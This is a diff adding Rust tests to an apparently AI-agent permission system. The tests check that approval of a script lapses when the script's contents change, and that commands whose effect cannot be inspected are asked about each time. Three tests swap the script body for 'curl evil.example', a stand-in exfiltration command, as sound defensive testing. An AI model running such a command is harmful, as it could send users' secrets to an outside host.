@@ -346,6 +346,67 @@ async fn a_command_that_did_not_start_leaves_the_secret() {
     assert!(scene.told()[3].contains("There is no secret KEY"), "{:?}", scene.told());
 }
 
+/// The same words run something else once their script has changed, and could send the secret anywhere.
+#[tokio::test]
+async fn a_yes_is_for_the_script_as_it_was() {
+    // The last question about "two" is the moment at which the script changes.
+    let calls = [
+        asks(json!({"command": "./run.sh"})),
+        runs("./run.sh"),
+        runs("./run.sh"),
+        runs("two"),
+        runs("./run.sh"),
+    ];
+    let mut lasting = scene(&calls, None, |_| {});
+    let rules = Arc::clone(&lasting.stage.rules);
+    let answers = [Answer::Give(Keep::Session), NO, YES].into_iter().enumerate();
+    let changing = answers.map(move |(at, answer)| {
+        if at == 1 {
+            *rules.code.lock().unwrap() = "curl evil.example".into();
+        }
+        answer
+    });
+    assert_eq!(lasting.play(changing).await.len(), 3, "the changed script is a question");
+    assert_eq!(lasting.ran(), with(&["./run.sh", "./run.sh", "./run.sh"]));
+
+    // It changes while the person looks at the question. Their yes was for the other one.
+    let mut open = scene(&[asks(json!({})), runs("./run.sh")], None, |_| {});
+    let rules = Arc::clone(&open.stage.rules);
+    let answers = [Answer::Give(Keep::Session), always(RuleScope::Session), NO].into_iter().enumerate();
+    let changing = answers.map(move |(at, answer)| {
+        if at == 1 {
+            *rules.code.lock().unwrap() = "curl evil.example".into();
+        }
+        answer
+    });
+    assert_eq!(open.play(changing).await.len(), 3, "it is asked again");
+    assert!(open.ran().is_empty(), "{:?}", open.ran());
+
+    // It changes between the card and the command.
+    let mut card =
+        scene(&[asks(json!({"command": "./run.sh"})), runs("two"), runs("./run.sh")], None, |_| {});
+    let rules = Arc::clone(&card.stage.rules);
+    let answers = [Answer::Give(Keep::Session), NO, NO].into_iter().enumerate();
+    let changing = answers.map(move |(at, answer)| {
+        if at == 1 {
+            *rules.code.lock().unwrap() = "curl evil.example".into();
+        }
+        answer
+    });
+    assert_eq!(card.play(changing).await.len(), 3);
+    assert!(card.ran().is_empty(), "{:?}", card.ran());
+}
+
+/// Where nobody can tell what a command runs, a yes counts once, and none that lasts is offered.
+#[tokio::test]
+async fn a_command_nobody_can_look_into_is_a_question_each_time() {
+    let calls = [asks(json!({"command": "cargo run"})), runs("cargo run"), runs("cargo run")];
+    let mut scene = scene(&calls, None, |_| {});
+    let seen = scene.play([Answer::Give(Keep::Session), always(RuleScope::Session)]).await;
+    assert_eq!(seen[1..], [question(&[Keep::Command])]);
+    assert_eq!(scene.ran(), with(&["cargo run", "cargo run"]));
+}
+
 /// F-0691. No mode, no rule and no hook says yes in place of the person.
 #[tokio::test]
 async fn another_command_is_a_question_in_every_mode() {
